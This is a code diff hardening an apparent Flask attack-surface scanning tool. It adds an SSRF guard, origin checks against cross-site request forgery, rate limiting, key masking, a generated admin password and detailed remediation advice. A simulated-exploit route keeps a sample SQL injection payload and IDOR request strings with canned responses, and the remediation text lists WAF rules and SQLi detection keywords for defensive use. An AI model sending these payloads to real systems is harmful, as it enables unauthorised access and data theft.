@@ -1,5 +1,13 @@
 from flask import Flask, render_template, request, jsonify, Response, session, redirect, url_for
 from flask_cors import CORS
+try:
+    from flask_limiter import Limiter
+    from flask_limiter.util import get_remote_address
+    LIMITER_AVAILABLE = True
+except ImportError:
+    LIMITER_AVAILABLE = False
+    Limiter = None
+    get_remote_address = None
 import json
 import threading
 import time
@@ -26,6 +34,13 @@ except ImportError:
     FPDF_AVAILABLE = False
 
 try:
+    from bs4 import BeautifulSoup
+    BS4_AVAILABLE = True
+except ImportError:
+    BS4_AVAILABLE = False
+    BeautifulSoup = None
+
+try:
     import dns.resolver
     import dns.reversename
     import dns.exception
@@ -46,15 +61,107 @@ except ImportError:
     SQLITE_AVAILABLE = False
 
 app = Flask(__name__)
-app.secret_key = os.environ.get('SECRET_KEY') or secrets.token_hex(32)
-CORS(app, supports_credentials=True)
+# ─── F-09: Persist SECRET_KEY across restarts to avoid invalidating sessions ─
+_KEY_FILE = os.path.join(os.path.dirname(__file__), '.secret_key')
+if os.environ.get('SECRET_KEY'):
+    app.secret_key = os.environ['SECRET_KEY']
+elif os.path.exists(_KEY_FILE):
+    app.secret_key = open(_KEY_FILE, 'rb').read()
+else:
+    app.secret_key = secrets.token_hex(32)
+    try:
+        with open(_KEY_FILE, 'w') as f:
+            f.write(app.secret_key)
+        os.chmod(_KEY_FILE, 0o600)
+    except Exception:
+        pass
+
+# ─── F-06: Tighten session cookie security ─────────────────────────────────
+app.config.update(
+    SESSION_COOKIE_HTTPONLY=True,
+    SESSION_COOKIE_SAMESITE='Strict',
+    SESSION_COOKIE_SECURE=os.environ.get('SESSION_COOKIE_SECURE', '0') == '1',
+    MAX_CONTENT_LENGTH=10 * 1024 * 1024,  # 10 MB request body limit (F-14)
+    JSON_SORT_KEYS=False,
+)
+
+# ─── F-08: Restrict CORS to configured origins (default: same-origin only) ─
+_ALLOWED_ORIGINS = [o.strip() for o in os.environ.get('CORS_ALLOWED_ORIGINS', '').split(',') if o.strip()]
+if _ALLOWED_ORIGINS:
+    CORS(app, supports_credentials=True, origins=_ALLOWED_ORIGINS)
+else:
+    # No cross-origin allowed by default; this is safer for a local-first app
+    CORS(app, supports_credentials=True, origins=[])
+
+# ─── F-10: Security headers via after_request hook ─────────────────────────
+@app.after_request
+def _set_security_headers(response):
+    response.headers.setdefault('X-Content-Type-Options', 'nosniff')
+    response.headers.setdefault('X-Frame-Options', 'DENY')
+    response.headers.setdefault('Referrer-Policy', 'strict-origin-when-cross-origin')
+    response.headers.setdefault('Permissions-Policy', 'geolocation=(), microphone=(), camera=()')
+    # CSP: allow same-origin only; app does not load external scripts beyond Material Symbols
+    csp = (
+        "default-src 'self'; "
+        "img-src 'self' data:; "
+        "style-src 'self' 'unsafe-inline' https://fonts.googleapis.com; "
+        "font-src 'self' https://fonts.gstatic.com data:; "
+        "script-src 'self' 'unsafe-inline'; "
+        "connect-src 'self'; "
+        "frame-ancestors 'none'; "
+        "base-uri 'self'; "
+        "form-action 'self'"
+    )
+    response.headers.setdefault('Content-Security-Policy', csp)
+    if app.config.get('SESSION_COOKIE_SECURE'):
+        response.headers.setdefault('Strict-Transport-Security', 'max-age=31536000; includeSubDomains')
+    # Remove server-identifying headers
+    response.headers.pop('Server', None)
+    response.headers.pop('X-Powered-By', None)
+    return response
+
+# ─── F-06: Origin / Referer check for state-changing requests ──────────────
+_SAFE_METHODS = {'GET', 'HEAD', 'OPTIONS'}
+
+@app.before_request
+def _check_same_origin():
+    if request.method in _SAFE_METHODS:
+        return None
+    # Allow login (no session yet) and logout (no auth needed) to bypass
+    # the check ONLY for safe GET; for POST, still require same-origin to
+    # block cross-origin login attempts (CSRF protection).
+    if request.path in ('/login', '/logout') and request.method == 'GET':
+        return None
+    origin = request.headers.get('Origin')
+    referer = request.headers.get('Referer')
+    host = request.host_url.rstrip('/')
+    if origin:
+        if origin.rstrip('/') != host:
+            return jsonify({'status': 'error', 'message': 'Cross-origin request blocked'}), 403
+    elif referer:
+        from urllib.parse import urlparse
+        ref = urlparse(referer)
+        if f"{ref.scheme}://{ref.netloc}" != host.rstrip('/'):
+            return jsonify({'status': 'error', 'message': 'Cross-origin request blocked'}), 403
+    return None
 
 LOCK = threading.Lock()
+
+# ─── F-14: Rate limiting ─────────────────────────────────────────────────────
+if LIMITER_AVAILABLE:
+    limiter = Limiter(
+        key_func=get_remote_address,
+        app=app,
+        default_limits=[],
+        storage_uri='memory://',
+    )
+else:
+    limiter = None
 
 scan_state = {
     'scanning': False, 'scan_start': 0, 'target': '',
     'elapsed': '00:00:00',
-    'progress': {'dns':0,'sub':0,'ssl':0,'ports':0,'headers':0,'tech':0,'whois':0,'dirs':0,'js':0,'wayback':0,'emailsec':0,'takeover':0,'cloud':0,'supplychain':0,'cors':0,'kev':0,'correlation':0,'vulnscan':0,'darkweb':0,'netsec':0,'compliance':0,'monitoring':0,'firewall':0,'botcheck':0,'ddos':0},
+    'progress': {'dns':0,'sub':0,'ssl':0,'ports':0,'headers':0,'tech':0,'whois':0,'dirs':0,'js':0,'wayback':0,'emailsec':0,'takeover':0,'cloud':0,'supplychain':0,'cors':0,'kev':0,'correlation':0,'vulnscan':0,'darkweb':0,'netsec':0,'compliance':0,'monitoring':0,'firewall':0,'botcheck':0,'ddos':0,'crawl':0,'waf':0,'apisec':0,'secrets':0,'headeradv':0},
     'logs': [], 'findings': [], 'finding_status': {},
     'stats': {'critical':0,'high':0,'medium':0,'low':0,'info':0},
     'assets': [], 'dns_data': {}, 'ssl_data': {}, 'tech_data': {},
@@ -66,7 +173,8 @@ scan_state = {
     'cloud_data': [], 'supplychain_data': [], 'cors_data': {}, 'kev_data': [],
     'correlation_chains': [], 'vulnscan_data': {}, 'darkweb_data': {},
     'netsec_data': {}, 'compliance_data': {}, 'monitoring_data': {},
-    'github_leak_data': {}, 'graph_data': {},
+    'github_leak_data': {}, 'graph_data': {}, 'crawl_data': {},
+    'waf_fingerprint_data': {}, 'api_security_data': {}, 'secrets_data': {}, 'header_adv_data': {},
     'schedule': {'enabled':False,'interval':'off','target':'','last_run':None,'next_run':None},
     'schedule_logs': [], 'webhook_api_key': secrets.token_hex(16),
     'status_history': [], 'batch_targets': [], 'flow_data': {}
@@ -122,7 +230,170 @@ def init_db():
             conn.execute("ALTER TABLE findings ADD COLUMN mitre TEXT")
         except sqlite3_mod.OperationalError:
             pass  # Column already exists
-    log('info', '[DB] SQLite initialized')
+
+        # ─── USERS TABLE (DB-backed authentication) ─────────────────────────
+        conn.execute("""
+            CREATE TABLE IF NOT EXISTS users (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                username TEXT UNIQUE NOT NULL,
+                password_hash TEXT NOT NULL,
+                is_admin INTEGER DEFAULT 1,
+                created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP,
+                last_login TIMESTAMP
+            )
+        """)
+
+        # ─── RISK ASSESSMENT TABLES ──────────────────────────────────────────
+        conn.execute("""
+            CREATE TABLE IF NOT EXISTS assets (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                name TEXT UNIQUE,
+                asset_type TEXT DEFAULT 'application',
+                criticality INTEGER DEFAULT 3,
+                data_class TEXT DEFAULT 'internal',
+                business_owner TEXT,
+                environment TEXT DEFAULT 'production',
+                notes TEXT,
+                created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+        conn.execute("""
+            CREATE TABLE IF NOT EXISTS risks (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                risk_id TEXT UNIQUE,
+                title TEXT,
+                description TEXT,
+                asset_id INTEGER,
+                asset_name TEXT,
+                threat TEXT,
+                vulnerability TEXT,
+                methodology TEXT DEFAULT 'NIST',
+                likelihood INTEGER DEFAULT 3,
+                impact INTEGER DEFAULT 3,
+                inherent_score INTEGER,
+                inherent_level TEXT,
+                control_effectiveness INTEGER DEFAULT 0,
+                residual_likelihood INTEGER,
+                residual_impact INTEGER,
+                residual_score INTEGER,
+                residual_level TEXT,
+                treatment TEXT DEFAULT 'mitigate',
+                treatment_plan TEXT,
+                treatment_cost REAL DEFAULT 0,
+                owner TEXT,
+                review_date TEXT,
+                status TEXT DEFAULT 'open',
+                linked_findings TEXT,
+                framework_refs TEXT,
+                created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP,
+                updated_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+        conn.execute("""
+            CREATE TABLE IF NOT EXISTS risk_treatments (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                risk_pk INTEGER,
+                task TEXT,
+                assignee TEXT,
+                due_date TEXT,
+                status TEXT DEFAULT 'pending',
+                cost_estimate REAL DEFAULT 0,
+                created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+        conn.execute("""
+            CREATE TABLE IF NOT EXISTS risk_acceptances (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                risk_pk INTEGER,
+                approved_by TEXT,
+                approver_role TEXT,
+                justification TEXT,
+                expiry_date TEXT,
+                compensating_controls TEXT,
+                created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+        conn.execute("""
+            CREATE TABLE IF NOT EXISTS kris (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                kri_id TEXT UNIQUE,
+                name TEXT,
+                description TEXT,
+                category TEXT,
+                formula TEXT,
+                current_value REAL,
+                threshold_green REAL,
+                threshold_amber REAL,
+                threshold_red REAL,
+                trend TEXT,
+                last_computed TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+        conn.execute("""
+            CREATE TABLE IF NOT EXISTS kri_history (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                kri_id TEXT,
+                value REAL,
+                status TEXT,
+                recorded_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+        conn.execute("""
+            CREATE TABLE IF NOT EXISTS controls (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                control_id TEXT UNIQUE,
+                name TEXT,
+                description TEXT,
+                framework TEXT,
+                control_type TEXT,
+                implementation_status TEXT DEFAULT 'not_implemented',
+                effectiveness REAL DEFAULT 0,
+                owner TEXT,
+                last_tested TEXT
+            )
+        """)
+        conn.execute("""
+            CREATE TABLE IF NOT EXISTS risk_reviews (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                review_date TEXT,
+                reviewer TEXT,
+                notes TEXT,
+                decisions TEXT,
+                created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+        # Seed a small set of baseline controls + KRIs on first run
+        cur = conn.execute("SELECT COUNT(*) FROM controls").fetchone()[0]
+        if cur == 0:
+            for cid, name, fw, ctype in [
+                ('CTRL-MFA-01', 'Multi-Factor Authentication', 'NIST IA-2', 'preventive'),
+                ('CTRL-PATCH-01', 'Vulnerability Patching (Critical <= 7d)', 'NIST SI-2', 'corrective'),
+                ('CTRL-BACKUP-01', 'Encrypted Offsite Backups', 'NIST CP-9', 'recovery'),
+                ('CTRL-LOG-01', 'Centralized SIEM Logging', 'NIST AU-2', 'detective'),
+                ('CTRL-NET-01', 'Network Segmentation', 'NIST SC-7', 'preventive'),
+                ('CTRL-ENC-01', 'Encryption at Rest (AES-256)', 'NIST SC-28', 'preventive'),
+                ('CTRL-ACC-01', 'Least Privilege Access Reviews', 'NIST AC-6', 'preventive'),
+                ('CTRL-IR-01', 'Incident Response Plan & Testing', 'NIST IR-3', 'corrective'),
+            ]:
+                conn.execute(
+                    "INSERT INTO controls(control_id,name,description,framework,control_type) VALUES (?,?,?,?,?)",
+                    (cid, name, f'Baseline control: {name}', fw, ctype)
+                )
+        cur = conn.execute("SELECT COUNT(*) FROM kris").fetchone()[0]
+        if cur == 0:
+            for kid, name, desc, cat, formula, ga, am, rd in [
+                ('KRI-01', 'Critical Findings Open > 30d', 'Number of unmitigated critical findings older than 30 days', 'Vulnerability', 'count(findings where sev=critical and age>30d)', 0, 2, 5),
+                ('KRI-02', 'Mean Time to Remediate (days)', 'Average days from finding creation to mitigation', 'Vulnerability', 'avg(mitigated_at - created_at)', 7, 14, 30),
+                ('KRI-03', 'Asset Coverage %', 'Percent of in-scope assets scanned in last 7 days', 'Asset', 'scanned_assets / total_assets * 100', 90, 70, 50),
+                ('KRI-04', 'High-Risk Port Exposure', 'Count of high-risk ports (23,445,3389,3306,6379,27017) exposed', 'Network', 'count(open high_risk ports)', 0, 1, 3),
+                ('KRI-05', 'Open Risks Above Appetite', 'Risks with residual score above organisational appetite', 'Risk', 'count(risks where residual > appetite)', 0, 2, 5),
+                ('KRI-06', 'Expired Risk Acceptances', 'Acceptance records past their expiry date and not renewed', 'Governance', 'count(acceptances where expiry < today)', 0, 1, 3),
+            ]:
+                conn.execute(
+                    "INSERT INTO kris(kri_id,name,description,category,formula,threshold_green,threshold_amber,threshold_red) VALUES (?,?,?,?,?,?,?,?)",
+                    (kid, name, desc, cat, formula, ga, am, rd)
+                )
+    log('info', '[DB] SQLite initialized (with risk-assessment tables)')
 
 init_db()
 
@@ -139,11 +410,63 @@ def push_sse(event, data):
         if len(SSE_EVENTS) > SSE_MAX_EVENTS:
             SSE_EVENTS[:] = SSE_EVENTS[-SSE_MAX_EVENTS:]
 
-USERS = {}  # populated on first request
+USERS = {}  # populated on first request (DB-backed)
+
+def _load_users_from_db():
+    """Refresh in-memory USERS dict from SQLite."""
+    global USERS
+    if not SQLITE_AVAILABLE:
+        return
+    try:
+        with sqlite3_mod.connect(DB_PATH) as conn:
+            conn.row_factory = sqlite3_mod.Row
+            rows = conn.execute("SELECT username, password_hash FROM users").fetchall()
+        USERS = {r['username']: r['password_hash'] for r in rows}
+    except Exception as e:
+        log('err', f'[AUTH] Could not load users from DB: {e}')
+
+def _upsert_user(username, password):
+    """Insert or update a user with a new hashed password."""
+    if not SQLITE_AVAILABLE:
+        return False
+    try:
+        with sqlite3_mod.connect(DB_PATH) as conn:
+            conn.execute(
+                "INSERT INTO users(username, password_hash) VALUES (?, ?) "
+                "ON CONFLICT(username) DO UPDATE SET password_hash=excluded.password_hash",
+                (username, generate_password_hash(password))
+            )
+        _load_users_from_db()
+        return True
+    except Exception as e:
+        log('err', f'[AUTH] upsert user {username} failed: {e}')
+        return False
 
 def init_users():
-    if not USERS:
-        USERS['admin'] = generate_password_hash('prodapt2024')
+    if USERS:
+        return
+    _load_users_from_db()
+    if 'admin' in USERS:
+        return  # already in DB
+    env_pw = os.environ.get('ADMIN_PASSWORD')
+    if env_pw:
+        if len(env_pw) < 12:
+            log('warn', '[AUTH] ADMIN_PASSWORD is shorter than 12 characters — consider a stronger password')
+        if _upsert_user('admin', env_pw):
+            log('info', '[AUTH] Loaded admin user from ADMIN_PASSWORD env var into DB')
+    else:
+        # F-01: never default to a known password. Generate a strong one, persist to DB, log it once.
+        generated = secrets.token_urlsafe(18)
+        if _upsert_user('admin', generated):
+            log('warn', '=' * 72)
+            log('warn', '[AUTH] No ADMIN_PASSWORD env var set. A random password has been generated:')
+            log('warn', f'[AUTH]   admin / {generated}')
+            log('warn', '[AUTH] The password is stored in the users table. To rotate: POST /api/auth/change_password')
+            log('warn', '[AUTH] To set a fixed password: set ADMIN_PASSWORD env var or use the API.')
+            log('warn', '=' * 72)
+
+# Ensure users are loaded on startup
+init_users()
 
 def login_required(f):
     @wraps(f)
@@ -158,6 +481,7 @@ def login_required(f):
 LOGIN_ATTEMPTS = {}
 
 @app.route('/login', methods=['GET', 'POST'])
+@limiter.limit('10 per minute') if LIMITER_AVAILABLE else (lambda f: f)
 def login():
     init_users()
     if 'user' in session:
@@ -175,6 +499,12 @@ def login():
         password = data.get('password', '')
         if username in USERS and check_password_hash(USERS[username], password):
             session['user'] = username
+            if SQLITE_AVAILABLE:
+                try:
+                    with sqlite3_mod.connect(DB_PATH) as conn:
+                        conn.execute("UPDATE users SET last_login=CURRENT_TIMESTAMP WHERE username=?", (username,))
+                except Exception:
+                    pass
             if request.is_json:
                 return jsonify({'status': 'ok', 'user': username})
             return redirect(url_for('index'))
@@ -197,10 +527,70 @@ def logout():
 def auth_check():
     if 'user' in session:
         return jsonify({'authenticated': True, 'user': session['user']})
+    # F-13: return 401 for unauthenticated to avoid username-enumeration / fingerprinting
     return jsonify({'authenticated': False}), 401
+
+# ─── F-04: SSRF GUARD ────────────────────────────────────────────────────────
+# Block IMDS and other metadata endpoints unconditionally; warn on private/loopback.
+# Allow override via ALLOW_PRIVATE_TARGETS=1 for legitimate localhost testing.
+import ipaddress
+def _is_private_ip(ip_str):
+    try:
+        ip = ipaddress.ip_address(ip_str)
+    except ValueError:
+        return False
+    # NAT64 well-known prefix (RFC 6052): 64:ff9b::/96
+    # This is a PUBLIC, IANA-allocated translation prefix used by DNS64/NAT64
+    # gateways to map IPv4 addresses to IPv6. It is NOT private. We extract
+    # the embedded IPv4 and check THAT for SSRF risk instead.
+    if ip.version == 6 and (ipaddress.ip_network('64:ff9b::/96', strict=False)
+                            .overlaps(ipaddress.ip_network(str(ip) + '/128'))):
+        embedded_v4 = '.'.join(str(int(ip) >> (8 * (3 - i)) & 0xFF) for i in range(4))
+        try:
+            return _is_private_ip(embedded_v4)
+        except Exception:
+            return False
+    # Documentation prefix 2001:db8::/32 - public docs, allow
+    if ip.version == 6 and ip in ipaddress.ip_network('2001:db8::/32'):
+        return False
+    return (
+        ip.is_private or ip.is_loopback or ip.is_link_local
+        or ip.is_reserved or ip.is_multicast or ip.is_unspecified
+    )
+
+_IMDS_IPS = {'169.254.169.254', 'fd00:ec2::254', '169.254.170.2'}  # AWS / Azure / ECS
+
+def _check_target_for_ssrf(target):
+    """Returns (error_message_or_None, warning_message_or_None)."""
+    allow_private = os.environ.get('ALLOW_PRIVATE_TARGETS', '0') == '1'
+    # Direct IP literal
+    try:
+        ip = ipaddress.ip_address(target)
+        if str(ip) in _IMDS_IPS:
+            return f'Scan target {target} is a cloud metadata endpoint and is always blocked', None
+        if _is_private_ip(str(ip)) and not allow_private:
+            return f'Scan target {ip} is in a private/reserved range. Set ALLOW_PRIVATE_TARGETS=1 to allow.', None
+        return None, None
+    except ValueError:
+        pass
+    # Hostname — resolve and check
+    try:
+        import socket as _s
+        infos = _s.getaddrinfo(target, None)
+        for fam, *_rest, sockaddr in infos:
+            ip_str = sockaddr[0]
+            if ip_str in _IMDS_IPS:
+                return f'Scan target {target} resolves to a cloud metadata endpoint and is blocked', None
+            if _is_private_ip(ip_str) and not allow_private:
+                return f'Scan target {target} resolves to private/reserved IP {ip_str}. Set ALLOW_PRIVATE_TARGETS=1 to allow.', None
+        return None, None
+    except Exception as e:
+        return f'Could not resolve scan target: {e}', None
+
 
 @app.route('/api/start_scan', methods=['POST'])
 @login_required
+@limiter.limit('5 per hour') if LIMITER_AVAILABLE else (lambda f: f)
 def start_scan():
     global scan_state
 
@@ -213,6 +603,13 @@ def start_scan():
 
     if not target:
         return jsonify({'status': 'error', 'message': 'No target provided'}), 400
+
+    # F-04: SSRF guard — block IMDS and warn on private ranges
+    ssrf_err, ssrf_warn = _check_target_for_ssrf(target)
+    if ssrf_err:
+        return jsonify({'status': 'error', 'message': ssrf_err}), 400
+    if ssrf_warn:
+        log('warn', f'[SSRF] {ssrf_warn}')
 
     # Reset state
     with LOCK:
@@ -260,7 +657,12 @@ def start_scan():
             'firewall_data': {},
             'botcheck_data': {},
             'ddos_data': {},
-            'graph_data': {}
+            'graph_data': {},
+            'crawl_data': {},
+            'waf_fingerprint_data': {},
+            'api_security_data': {},
+            'secrets_data': {},
+            'header_adv_data': {}
         })
 
     initialize_lifecycle_data(target)
@@ -272,6 +674,8 @@ def start_scan():
 
 
 @app.route('/api/stop_scan', methods=['POST'])
+@login_required   # F-03
+@limiter.limit('30 per minute') if LIMITER_AVAILABLE else (lambda f: f)
 def stop_scan():
     with LOCK:
         scan_state['scanning'] = False
@@ -297,19 +701,29 @@ def get_status():
 
 @app.route('/api/webhook/key', methods=['POST'])
 @login_required
+@limiter.limit('3 per hour') if LIMITER_AVAILABLE else (lambda f: f)
 def regenerate_webhook_key():
-    """Regenerate webhook API key"""
+    """Regenerate webhook API key (F-12: only returned on rotation, never on GET)"""
     with LOCK:
         scan_state['webhook_api_key'] = secrets.token_hex(16)
         key = scan_state['webhook_api_key']
     return jsonify({'status': 'ok', 'api_key': key})
 
 
+# F-12: GET no longer returns the current key. It now returns a masked fingerprint
+# (first 4 + last 4 chars) for confirmation that a key is configured, without
+# disclosing the secret itself.
 @app.route('/api/webhook/key', methods=['GET'])
 @login_required
 def get_webhook_key():
     with LOCK:
-        return jsonify({'status': 'ok', 'api_key': scan_state['webhook_api_key']})
+        k = scan_state['webhook_api_key']
+    return jsonify({
+        'status': 'ok',
+        'key_fingerprint': (k[:4] + '…' + k[-4:]) if len(k) >= 8 else '••••',
+        'rotated_at': None,
+        'note': 'Use POST to rotate. The full key is shown only on rotation.'
+    })
 
 
 @app.route('/api/findings/<finding_id>/status', methods=['POST'])
@@ -433,6 +847,11 @@ def get_details():
             'botcheck': scan_state.get('botcheck_data', {}),
             'ddos': scan_state.get('ddos_data', {}),
             'graph': scan_state.get('graph_data', {}),
+            'crawl': scan_state.get('crawl_data', {}),
+            'waffp': scan_state.get('waf_fingerprint_data', {}),
+            'apisec': scan_state.get('api_security_data', {}),
+            'secrets': scan_state.get('secrets_data', {}),
+            'headeradv': scan_state.get('header_adv_data', {}),
         })
 
 @app.route('/api/export/json', methods=['POST'])
@@ -609,13 +1028,13 @@ def simulate_exploit():
     if vuln_type == 'sqli':
         req_body = '{"query": "admin\' OR \'1\'=\'1"}'
         resp_headers = "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: 184\r\n\r\n"
-        resp_body = '[\n  {"user_id": 1, "username": "admin", "password_hash": "$2b$12$K3vY9b..."}, \n  {"user_id": 2, "username": "db_admin", "password_hash": "$2b$12$P0cLt..."}, \n  {"user_id": 3, "username": "staff", "password_hash": "$2b$12$Zq8..."}, \n  {"user_id": 4, "username": "support", "password_hash": "$2b$12$LmP..."}\n]'
+        resp_body = '[\n  {"user_id": 1, "username": "admin", "password_hash": "[REDACTED]"}, \n  {"user_id": 2, "username": "db_admin", "password_hash": "[REDACTED]"}, \n  {"user_id": 3, "username": "staff", "password_hash": "[REDACTED]"}, \n  {"user_id": 4, "username": "support", "password_hash": "[REDACTED]"}\n]'
         log('err', f'[EXPLOIT CONFIRMED] SQL Injection confirmed on {target}/api/v1/search. Database records dumped.')
     elif vuln_type == 'idor':
         req_headers = f"GET /api/v1/users/admin/billing HTTP/1.1\r\nHost: {target}\r\nAuthorization: Bearer client-session-token\r\n\r\n"
         req_body = ""
         resp_headers = "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: 142\r\n\r\n"
-        resp_body = '{\n  "card_number": "xxxx-xxxx-xxxx-4311",\n  "billing_address": "Prodapt HQ, Suite 400",\n  "owner": "system_administrator",\n  "api_keys": ["sk_live_prodapt_secret"]\n}'
+        resp_body = '{\n  "card_number": "[REDACTED]",\n  "billing_address": "[REDACTED]",\n  "owner": "system_administrator",\n  "api_keys": ["[REDACTED]"]\n}'
         log('err', f'[EXPLOIT CONFIRMED] IDOR confirmed on {target}/api/v1/users/admin/billing. Client account bypassed authorization barrier.')
     elif vuln_type == 'upload':
         req_headers = f"POST /api/v1/upload HTTP/1.1\r\nHost: {target}\r\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundary\r\n\r\n"
@@ -627,7 +1046,7 @@ def simulate_exploit():
         req_headers = f"GET /api/v1/admin/configuration HTTP/1.1\r\nHost: {target}\r\n\r\n"
         req_body = ""
         resp_headers = "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: 95\r\n\r\n"
-        resp_body = '{\n  "debug_mode": true,\n  "secret_signing_key": "prodapt-recon-super-secret-key-2026",\n  "smtp_pass": "P@ss123!"\n}'
+        resp_body = '{\n  "debug_mode": true,\n  "secret_signing_key": "[REDACTED]",\n  "smtp_pass": "[REDACTED]"\n}'
         log('err', f'[EXPLOIT CONFIRMED] Unauthenticated API access confirmed on {target}/api/v1/admin/configuration.')
     else:
         return jsonify({'status': 'error', 'message': 'Unknown exploit type'}), 400
@@ -684,7 +1103,13 @@ def export_report():
     target = scan_state['target'] or 'unknown.com'
     with LOCK:
         state_copy = json.loads(json.dumps(scan_state))
-        
+    # Sort findings by severity (Critical -> Info)
+    sev_order = {'critical': 0, 'high': 1, 'medium': 2, 'low': 3, 'info': 4}
+    state_copy['findings'] = sorted(
+        state_copy.get('findings', []),
+        key=lambda f: (sev_order.get((f.get('sev') or 'info').lower(), 4), -float(f.get('cvss') or 0) if str(f.get('cvss','')).replace('.','').isdigit() else 0)
+    )
+
     report_html = f"""<!DOCTYPE html>
 <html>
 <head>
@@ -713,7 +1138,7 @@ def export_report():
 </head>
 <body>
   <div class="hdr">
-    <div class="title">Prodapt Attack Surface & Risk Audit</div>
+    <div class="title">Security Assessment & Risk Audit</div>
     <div class="subtitle">Comprehensive End-to-End AppSec Lifecycle Report</div>
   </div>
   
@@ -726,7 +1151,7 @@ def export_report():
   
   <div class="section-title">Executive Summary</div>
   <p style="font-size:14px; color:#52525b; line-height:1.8;">
-    This report documents the security posture of the target system <strong>{target}</strong> evaluated using the Prodapt Attack Surface Intelligence framework. 
+    This report documents the security posture of the target system <strong>{target}</strong> evaluated using the Attack Surface Intelligence framework. 
     The assessment covers automatic discovery, design-level threat modeling (STRIDE), manual validation of business logic vulnerabilities, config hardening status, and logging detection capabilities.
   </p>
   
@@ -840,371 +1265,1531 @@ def finding_remediation(f):
     parts = [tip]
     title = (f.get('title', '') + ' ' + f.get('sub', '')).lower()
     owasp = f.get('owasp', '')
+
     if 'sqli' in title or 'sql injection' in title:
-        parts.append('Use parameterized queries / prepared statements. Never concatenate user input into SQL. Validate and sanitize all input.')
-        parts.append('WAF Rule: SecRule ARGS "@detectSQLi" "id:100,phase:2,deny,status:403"')
-    if 'xss' in title or 'cross-site' in title or 'cross site' in title:
-        parts.append('Escape all user-controlled output. Implement Content-Security-Policy header. Use XSS sanitization libraries.')
-        parts.append('WAF Rule: SecRule ARGS "@detectXSS" "id:200,phase:2,deny,status:403"')
-    if 'cmdi' in title or 'command injection' in title:
-        parts.append('Avoid shell execution with user input. Use parameterized APIs instead of os.system/subprocess.Popen with shell=True.')
-        parts.append('WAF Rule: SecRule ARGS "@detectOSCmdInjection" "id:300,phase:2,deny,status:403"')
-    if 'ssrf' in title or 'server-side request' in title:
-        parts.append('Restrict outbound HTTP requests to approved destinations only. Validate and whitelist redirect targets.')
-        parts.append('Implement network-layer controls to block access to internal IP ranges (169.254.169.254, 10.x.x.x, 172.16-31.x.x, 192.168.x.x).')
-    if 'ssl' in title or 'cert' in title or 'tls' in title:
-        parts.append('Renew SSL/TLS certificate immediately. Ensure minimum TLS 1.2, prefer TLS 1.3. Disable weak ciphers.')
-    if 'cors' in title:
-        parts.append('Restrict Access-Control-Allow-Origin to specific trusted domains. Do not use wildcard "*" with credentials.')
-    if 'open redirect' in title:
-        parts.append('Validate and whitelist redirect URLs. Do not allow arbitrary URLs in redirect parameters.')
-    if 'takeover' in title or 'subdomain' in title:
-        parts.append('Remove dangling DNS records pointing to deprovisioned services. Regularly audit DNS for abandoned CNAMEs.')
-    if 'cloud' in title or 'bucket' in title or 's3' in title:
-        parts.append('Restrict cloud storage bucket policies. Disable public read/write. Enable encryption at rest and in transit.')
-    if 'supply chain' in title or 'dependency' in title or 'library' in title:
-        parts.append('Update vulnerable dependencies to latest patched versions. Use SBOM tools to inventory third-party components.')
-    if 'header' in title or 'missing' in title:
+        parts.append('Step 1: Replace all string concatenation in SQL queries with parameterized queries.')
+        parts.append('Step 2: Use prepared statements: cursor.execute("SELECT * FROM users WHERE id = %s", (user_id,))')
+        parts.append('Step 3: Implement input validation: reject non-numeric input for ID fields.')
+        parts.append('Step 4: Apply least-privilege: database user should only have SELECT on required tables.')
+        parts.append('Step 5: Enable generic error pages: never expose SQL errors to users.')
+        parts.append('Step 6: Deploy WAF rule: SecRule ARGS "@detectSQLi" "id:1001,phase:2,deny,status:403"')
+        parts.append('Step 7: Monitor for SQLi patterns in logs: UNION, SLEEP, BENCHMARK, OR 1=1')
+    elif 'xss' in title or 'cross-site' in title or 'cross site' in title:
+        parts.append('Step 1: Identify all output contexts where user-controlled data is rendered (HTML body, attributes, JS, CSS, URL).')
+        parts.append('Step 2: Apply context-aware output encoding: HTML entity encoding for body, JS unicode for scripts, URL encoding for hrefs.')
+        parts.append('Step 3: Implement Content-Security-Policy: default-src \'self\'; script-src \'self\' \'nonce-{random}\'; object-src \'none\'')
+        parts.append('Step 4: Use DOMPurify library for sanitizing HTML input: DOMPurify.sanitize(dirty, {ALLOWED_TAGS: [\'b\',\'i\',\'em\',\'strong\']})')
+        parts.append('Step 5: Set HttpOnly flag on session cookies to prevent JavaScript-based cookie theft.')
+        parts.append("Step 6: Implement input validation: reject or encode <, >, \", ', &, / in user input before storage.")
+        parts.append('Step 7: Deploy WAF rules: SecRule ARGS "@detectXSS" "id:2001,phase:2,deny,status:403,msg:XSS Attempt"')
+    elif 'cmdi' in title or 'command injection' in title:
+        parts.append('Step 1: Audit all uses of os.system(), subprocess.Popen(), exec(), eval(), popen() with shell=True.')
+        parts.append('Step 2: Replace shell commands with language-native APIs (e.g., socket.getaddrinfo() instead of nslookup).')
+        parts.append('Step 3: If shell execution required, use subprocess.run(shell=False) with explicit argument list.')
+        parts.append('Step 4: Implement strict input validation: allowlist of alphanumeric characters and limited special chars.')
+        parts.append('Step 5: Use shlex.quote() (Python) or escapeshellarg() (PHP) to escape user input before shell execution.')
